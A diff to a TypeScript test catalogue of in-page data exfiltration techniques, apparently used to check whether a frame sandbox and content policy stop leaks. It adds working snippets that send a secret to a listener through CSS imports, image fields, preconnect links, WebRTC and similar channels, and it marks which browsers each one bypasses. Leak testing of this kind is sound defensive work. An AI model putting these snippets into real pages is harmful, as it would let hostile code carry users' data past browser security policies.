@@ -1,6 +1,6 @@
 /**
- * Every way we know to get something out of a page. Each function runs inside the page, as hostile code would, and tries
- * to reach a listener. So it may use nothing but its argument.
+ * Ways to get something out of a page. Each function runs inside the page, as hostile code would, and tries to reach a
+ * listener. So it may use nothing but its argument. everything.ts looks for ways that are missing here.
  */
 
 export interface Target {
@@ -20,15 +20,19 @@ export type Browser = "chromium" | "firefox" | "webkit";
 
 export interface Way {
   name: string;
-  /** Tools have no document, so most ways don't exist where they run. */
+  /** Tools have no document, so most ways don't exist where they run, in no browser. */
   where: "document" | "tool" | "both";
   /** Who hears of it: a listener of its own, the page's own server, or a name server. */
   heardBy: "listener" | "home" | "names";
   /** It leaves the page or ends it, so nothing else can be tried there afterwards. */
   isLast?: true;
-  /** Browsers in which it gets nothing out of a frame, even without the lock. */
+  /** Browsers in which it gets nothing out, even without the lock. docs/demo.md has all these lists too. */
   notIn?: Browser[];
-  /** Browsers in which it stays open if the host doesn't send the headers. docs/demo.md names these too. */
+  /** The same for browsers in which only a tool gets nothing out with it. */
+  notInTool?: Browser[];
+  /** Browsers in which the sandbox and the policy don't stop it. */
+  pastPolicy?: Browser[];
+  /** Browsers in which it stays open if the host doesn't send the headers. */
   needsHeaders?: Browser[];
   rel?: string;
   run(target: Target): unknown;
@@ -81,7 +85,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "beacon",
-    where: "both",
+    where: "document",
     heardBy: "listener",
     run: ({ address, secret }) => navigator.sendBeacon(`http://${address}/${secret}`, secret),
   },
@@ -129,6 +133,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "font",
+    notInTool: ["webkit"],
     where: "both",
     heardBy: "listener",
     run: ({ address, secret }) => new FontFace("leak", `url("http://${address}/${secret}")`).load(),
@@ -138,7 +143,7 @@ export const WAYS: readonly Way[] = [
     where: "document",
     heardBy: "listener",
     run: ({ address, secret }) => {
-      document.body.style.backgroundImage = `url("http://${address}/${secret}")`;
+      document.documentElement.style.backgroundImage = `url("http://${address}/${secret}")`;
     },
   },
   {
@@ -160,6 +165,43 @@ export const WAYS: readonly Way[] = [
       link.rel = "stylesheet";
       link.href = `http://${address}/${secret}`;
       document.head.append(link);
+    },
+  },
+  {
+    name: "@import put into a style sheet that is there",
+    where: "document",
+    heardBy: "listener",
+    run: ({ address, secret }) =>
+      document.styleSheets[0]?.insertRule(`@import url("http://${address}/${secret}");`),
+  },
+  {
+    name: "style sheet by a processing instruction",
+    where: "document",
+    heardBy: "listener",
+    run: ({ address, secret }) => {
+      const sheet = document.createProcessingInstruction(
+        "xml-stylesheet",
+        `href="http://${address}/${secret}" type="text/css"`,
+      );
+      document.insertBefore(sheet, document.documentElement);
+    },
+  },
+  {
+    name: "background as an attribute",
+    where: "document",
+    heardBy: "listener",
+    run: ({ address, secret }) =>
+      document.body.setAttribute("background", `http://${address}/${secret}`),
+  },
+  {
+    name: "text field turned into an image",
+    where: "document",
+    heardBy: "listener",
+    run: ({ address, secret }) => {
+      const field = document.querySelector("input");
+      if (field === null) throw new Error("no field");
+      field.type = "image";
+      field.src = `http://${address}/${secret}`;
     },
   },
   {
@@ -196,6 +238,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "frame inside the frame",
+    pastPolicy: ["chromium"],
     where: "document",
     heardBy: "listener",
     run: ({ address, secret }) => {
@@ -301,9 +344,56 @@ export const WAYS: readonly Way[] = [
     heardBy: "listener",
     run: loadAhead,
   },
-  { name: "preconnect", rel: "preconnect", where: "document", heardBy: "listener", run: loadAhead },
+  {
+    name: "preconnect",
+    pastPolicy: ["chromium", "firefox", "webkit"],
+    rel: "preconnect",
+    where: "document",
+    heardBy: "listener",
+    run: loadAhead,
+  },
+  {
+    name: "preconnect by a class of one's own",
+    pastPolicy: ["chromium", "firefox"],
+    notIn: ["webkit"],
+    where: "document",
+    heardBy: "listener",
+    run: ({ address, secret }) => {
+      class Own extends HTMLLinkElement {}
+      customElements.define("own-link", Own, { extends: "link" });
+      const link = new Own();
+      link.rel = "preconnect";
+      link.href = `http://${address}/${secret}`;
+      document.head.append(link);
+    },
+  },
+  {
+    name: "preconnect by appendHTMLUnsafe",
+    pastPolicy: ["chromium"],
+    notIn: ["firefox", "webkit"],
+    where: "document",
+    heardBy: "listener",
+    run: ({ address, secret }) => {
+      const head = document.head as unknown as { appendHTMLUnsafe(html: string): void };
+      head.appendHTMLUnsafe(`<link rel="preconnect" href="http://${address}/${secret}">`);
+    },
+  },
+  {
+    name: "preconnect by streamAppendHTMLUnsafe",
+    pastPolicy: ["chromium"],
+    notIn: ["firefox", "webkit"],
+    where: "document",
+    heardBy: "listener",
+    run: async ({ address, secret }) => {
+      const head = document.head as unknown as { streamAppendHTMLUnsafe(): WritableStream<string> };
+      const writer = head.streamAppendHTMLUnsafe().getWriter();
+      await writer.write(`<link rel="preconnect" href="http://${address}/${secret}">`);
+      await writer.close();
+    },
+  },
   {
     name: "dns-prefetch",
+    pastPolicy: ["chromium", "firefox", "webkit"],
     where: "document",
     heardBy: "names",
     run: ({ name }) => {
@@ -315,6 +405,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "preconnect to a name",
+    pastPolicy: ["chromium", "firefox", "webkit"],
     where: "document",
     heardBy: "names",
     run: ({ name }) => {
@@ -326,6 +417,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "name of a link, looked up ahead",
+    pastPolicy: ["firefox"],
     notIn: ["chromium", "webkit"],
     where: "document",
     heardBy: "names",
@@ -342,7 +434,8 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "WebRTC over UDP",
-    where: "both",
+    pastPolicy: ["chromium", "firefox", "webkit"],
+    where: "document",
     heardBy: "listener",
     run: async ({ address }) => {
       const connection = new RTCPeerConnection({ iceServers: [{ urls: `stun:${address}` }] });
@@ -352,7 +445,8 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "WebRTC over TCP",
-    where: "both",
+    pastPolicy: ["chromium", "firefox", "webkit"],
+    where: "document",
     heardBy: "listener",
     run: async ({ address, secret }) => {
       const relay = {
@@ -405,6 +499,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "download",
+    pastPolicy: ["chromium"],
     where: "document",
     heardBy: "listener",
     isLast: true,
@@ -453,6 +548,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "link to a new tab",
+    pastPolicy: ["webkit"],
     where: "document",
     heardBy: "listener",
     isLast: true,
@@ -466,6 +562,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "address of the frame",
+    pastPolicy: ["chromium"],
     needsHeaders: ["chromium"],
     where: "document",
     heardBy: "listener",
@@ -476,6 +573,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "address of the frame, with a text in its name",
+    pastPolicy: ["chromium"],
     needsHeaders: ["chromium"],
     where: "document",
     heardBy: "names",
@@ -493,6 +591,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "link in the frame",
+    pastPolicy: ["chromium"],
     where: "document",
     heardBy: "listener",
     isLast: true,
@@ -505,6 +604,7 @@ export const WAYS: readonly Way[] = [
   },
   {
     name: "refresh of the frame",
+    pastPolicy: ["chromium"],
     where: "document",
     heardBy: "listener",
     isLast: true,
